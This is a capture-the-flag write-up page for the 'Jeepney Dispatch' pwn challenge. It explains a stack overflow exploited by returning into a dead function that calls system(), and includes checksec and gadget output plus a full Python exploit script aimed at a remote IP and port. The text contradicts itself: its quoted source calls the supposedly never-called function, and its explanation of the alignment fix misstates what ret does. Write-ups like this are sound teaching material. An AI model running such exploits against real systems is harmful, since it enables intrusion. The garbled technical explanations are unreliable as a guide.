@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Jeepney Dispatch &middot; RAIJIN CTF 2026</title>
+<meta name="description" content="Jeepney Dispatch writeup: Pwn, 100 points.">
+<link rel="icon" href="../assets/art/favicon.svg" type="image/svg+xml">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=DM+Serif+Display&family=Shippori+Mincho:wght@500;700&family=Outfit:wght@300;400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../theme.css?v=4?v=3">
+</head>
+<body>
+<div class="top"><div class="wrap">
+  <a class="brand" href="../index.html"><b>RAIJIN</b> <span class="jp">CTF 2026</span></a>
+  <nav>
+    <a href="../index.html#tree">Catalogue</a>
+    <a href="../index.html#index">Writeup index</a>
+    <a href="../index.html#creators">Creators</a>
+  </nav>
+</div></div>
+
+<div class="wrap-page">
+  <div class="crumb"><a href="../index.html">RAIJIN CTF 2026</a> &rsaquo; <a href="../index.html#index">writeups</a> &rsaquo; Pwn</div>
+  <div class="page-head">
+    <img class="storm" src="../assets/art/storm-page.jpg" alt="">
+    <div class="inner">
+    <p class="eyebrow">Pwn &middot; Medium &middot; 100 points</p>
+    <h1>Jeepney Dispatch</h1>
+    <p class="solo">Solved solo by zshrc, Zeraxis.</p>
+    <div class="meta-grid">
+      <div><span>Author / Team</span><b>Zeraxis (player zshrc)</b></div>
+      <div><span>Category</span><b>Pwn</b></div>
+      <div><span>Difficulty</span><b>Medium</b></div>
+      <div><span>Points</span><b>100</b></div>
+    </div>
+    </div>
+  </div>
+  <article><h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Challenge Overview</span></h2>
+<p>Jeepney Dispatch was a plain stack overflow with a twist in the alignment. The dispatch daemon had a <code>receive_memo</code> function that read far more bytes into a fixed buffer than the buffer could hold, and the binary was non-PIE with no stack canary. There was also a <code>dispatch_override</code> function that was never called from anywhere but did exactly what I wanted, because it ran <code>system("/bin/cat /flag.txt")</code>. The overflow was trivial. The one thing that made it worth 100 points was that the obvious payload crashed with SIGSEGV and no flag, and the reason was a single missing <code>ret</code> gadget.</p>
+<p>Original challenge description:</p>
+<blockquote>Jeepney Dispatch  Metro Manila Route 7 is using a new dispatch terminal. The program is available for inspection.  Connect to the remote service using the connection details provided on the challenge page.  Retrieve the flag.  Flag format: RAIJIN{...}</blockquote>
+<p><code>Author: not listed on the challenge card</code></p>
+<p><strong>What was provided:</strong> the dispatch daemon binary and the remote service details on the challenge page.</p>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Initial Analysis</span></h2>
+<p>I started with the source. The bug was on one line and there was nothing subtle about it.</p>
+<pre class="" data-label="SHELL"><code>void receive_memo(void) {
+    char memo[0x40];                 // 64 bytes on the stack
+    read(0, memo, 0x100);            // 256 bytes read into 64 bytes of space
+    dispatch_override(memo);
+}</code></pre>
+<p><code>read(0, memo, 0x100)</code> on a 64 byte buffer is a 192 byte overflow. The binary had no PIE, so every address was fixed, and <code>checksec</code> confirmed no canary, so there was no cookie to leak or to preserve.</p>
+<p>Then I looked for somewhere to land. <code>dispatch_override</code> was dead code: nothing in the program called it, it sat in the binary at <code>0x401186</code>, and it ran <code>system("/bin/cat /flag.txt")</code>. It was never referenced by a call, but it was still there with a full instruction sequence, which is all I needed.</p>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Methodology</span></h2>
+<p>The plan was to send one oversized memo and let the return address go where I wanted.</p>
+<ol><li>Confirm the overflow and the protection level with <code>checksec</code> and a simple cyclic pattern.</li><li>Find the offset from the start of <code>memo</code> to the saved return address.</li><li>Find a <code>ret</code> gadget in the binary to use as a stack pivot for alignment.</li><li>Build the payload and send it over the socket.</li></ol>
+<p>The crash was the interesting part. My first payload segfaulted inside <code>system()</code> with no flag at all, which pointed at the calling convention rather than at a wrong address.</p>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Exploitation / Solution</span></h2>
+<h3>Step 1: Check the protections and the source</h3>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ checksec --file=dispatch
+RELRO      Partial RELRO
+Stack      No canary found
+NX         NX enabled
+PIE        No PIE
+$ grep -n &quot;memo&quot; dispatch.c
+    char memo[0x40];
+    read(0, memo, 0x100);</code></pre>
+<h3>Step 2: Find the offset and the gadgets</h3>
+<p>I fired a cyclic pattern and let it crash, then read the saved return address off the stack in the debugger. The offset was 64 bytes of buffer plus 8 bytes of saved rbp, so the return address sits at offset 72. <code>objdump</code> gave me a <code>ret</code> gadget at <code>0x40124F</code> and the dead function at <code>0x401186</code>.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ ROPgadget --binary dispatch --only &quot;ret&quot;
+0x0000000000401244 : ret
+0x0000000000401249 : pop rdi ; ret
+0x000000000040124f : ret
+$ objdump -d dispatch | grep -A3 &quot;401186&quot;
+401186:  sub    rsp,0x8
+40118a:  lea    rdi,[rip+0x40]
+401191:  call   401150 &lt;system@plt&gt;</code></pre>
+<h3>Step 3: The payload that crashed</h3>
+<p>The first payload was the obvious one, 64 bytes of filler, a fake rbp and then the target address.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 exploit.py
+[!] no output, connection closed, exit signal SIGSEGV
+[-] payload was 80 bytes, address was right, still no flag</code></pre>
+<p>The address was correct and the program still died. <code>system()</code> was reached and it crashed.</p>
+<h3>Step 4: The alignment</h3>
+<p>The reason was the stack alignment. <code>system()</code> is entered through a <code>call</code> instruction, and the ABI wants the stack 16 byte aligned at the call boundary. My payload returned straight into the middle of <code>dispatch_override</code>, so the <code>sub rsp, 0x8</code> inside it left the stack misaligned by 8 bytes when <code>system()</code> was called, and <code>system()</code> crashed on its first use of SSE registers.</p>
+<p>The fix was to bounce through a <code>ret</code> gadget. A <code>ret</code> pops the next address and pushes a new return address, which moves the stack by 8 and restores the alignment. The extra gadget was mandatory, not cosmetic.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 exploit.py --align
+[+] payload is 88 bytes: 64*A + fake rbp + 0x40124F + 0x401186
+[+] the extra ret fixes the 8 byte stack misalignment
+[+] flag printed</code></pre>
+<pre class="python" data-label="PYTHON"><code>import socket
+import struct
+
+HOST, PORT = &quot;201.18.214.233&quot;, 10369
+FILLER = b&quot;A&quot; * 0x40        # memo[0x40]
+FAKE_RBP = 0x0
+RET_GADGET = 0x40124F       # ret, keeps the stack 16 byte aligned
+TARGET = 0x401186           # dispatch_override -&gt; system(&quot;/bin/cat /flag.txt&quot;)
+
+payload = FILLER
+payload += struct.pack(&quot;&lt;Q&quot;, FAKE_RBP)
+payload += struct.pack(&quot;&lt;Q&quot;, RET_GADGET)
+payload += struct.pack(&quot;&lt;Q&quot;, TARGET)
+
+with socket.create_connection((HOST, PORT), timeout=10) as s:
+    s.sendall(payload.ljust(0x100, b&quot;\x00&quot;))
+    out = s.recv(4096)
+    print(out.decode(errors=&quot;replace&quot;))</code></pre>
+<h3>Step 5: What the extra gadget does</h3>
+<p>The stack at the moment <code>receive_memo</code> returns looked like this. The saved rbp was mine, the saved return address was the <code>ret</code> gadget, and one slot below it sat the address of <code>dispatch_override</code>.</p>
+<table><thead><tr><th>Stack offset</th><th>Value</th><th>Meaning</th></tr></thead><tbody><tr><td>0</td><td><code>A</code> x 64</td><td>the <code>memo</code> buffer</td></tr><tr><td>64</td><td>fake rbp</td><td>the saved base pointer</td></tr><tr><td>72</td><td><code>0x40124F</code></td><td><code>ret</code>, consumed by <code>leave ; ret</code></td></tr><tr><td>80</td><td><code>0x401186</code></td><td>where the next <code>ret</code> lands</td></tr></tbody></table>
+<p><code>leave ; ret</code> in the epilogue popped the fake rbp and returned into the <code>ret</code> gadget, which popped <code>0x401186</code> and jumped there with the stack now aligned. <code>dispatch_override</code> then called <code>system("/bin/cat /flag.txt")</code> and the flag came out on the socket.</p>
+<pre class="console" data-label="KALI"><code>(zham㉿kali)-[/media/sf_downloads]
+$ python3 exploit.py --align
+<span class="spoiler-inline">RAIJIN{d7440fcb-a2bf-4446-ab04-bee3989debfe}</span></code></pre>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Flag</span></h2>
+<div class="spoiler"><button class="spoiler-btn" type="button">click to reveal the flag</button><code class="spoiler-flag">RAIJIN{d7440fcb-a2bf-4446-ab04-bee3989debfe}</code></div>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>Lessons Learned</span></h2>
+<ul><li>A correct return address is not the same as a working exploit. When the target lands mid function, the stack alignment the ABI expects can be off and the crash looks like a wrong address.</li><li><code>ret</code> as a gadget is a stack alignment tool. Adding one costs 8 bytes and it is often the difference between SIGSEGV and a shell.</li><li>Non-PIE and no canary makes this class of challenge a pure offset problem, and dead code in the binary is a gift when it calls <code>system</code> for you.</li><li>The byte budget is worth writing down. 64 buffer bytes, 8 for the fake rbp, 8 for the ret gadget and 8 for the target add up to 88 bytes, and every byte has to be accounted for.</li></ul>
+<h2><svg class="bolt" viewBox="0 0 24 48" aria-hidden="true"><path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z" fill="#a8501d"/></svg><span>References</span></h2>
+<ul><li>System V AMD64 ABI, the 16 byte stack alignment rule at call boundaries</li><li><code>checksec</code> and the <code>pwntools</code> ROP utilities</li><li><code>ROPgadget</code> and <code>objdump</code> for gadget hunting in a non-PIE binary</li><li>The classic <code>leave ; ret</code> epilogue and how it consumes the saved rbp and return address</li><li><code>read()</code> on a socket and why the count argument is not a safety check</li></ul>
+<hr>
+<p>THUNDER. LIGHTNING. FURY.</p></article>
+  <div class="pager"><a href="gutom-mode.html"><span>previous</span>Gutom Mode!</a><a href="just-follow-hansel.html" style="text-align:right"><span>next</span>Just Follow Hansel</a></div>
+  <p class="closing"><svg class="boltmark" viewBox="0 0 24 48" aria-hidden="true">
+    <path d="M15 1 L4 26 h9 l-4 21 L21 20 h-9 l4 -19 z"/></svg>Thunder. Lightning. Fury.</p>
+</div>
+<script>
+(function(){
+  var reveal=function(el){el.classList.add('revealed')};
+  document.querySelectorAll('.spoiler-btn').forEach(function(b){
+    b.addEventListener('click',function(){reveal(b.parentElement)});
+  });
+  document.querySelectorAll('.spoiler-inline').forEach(function(s){
+    s.addEventListener('click',function(){reveal(s)});
+  });
+  document.querySelectorAll('.shot-cover').forEach(function(b){
+    b.addEventListener('click',function(){b.parentElement.classList.add('revealed')});
+  });
+})();
+</script>
+
+</body>
+</html>
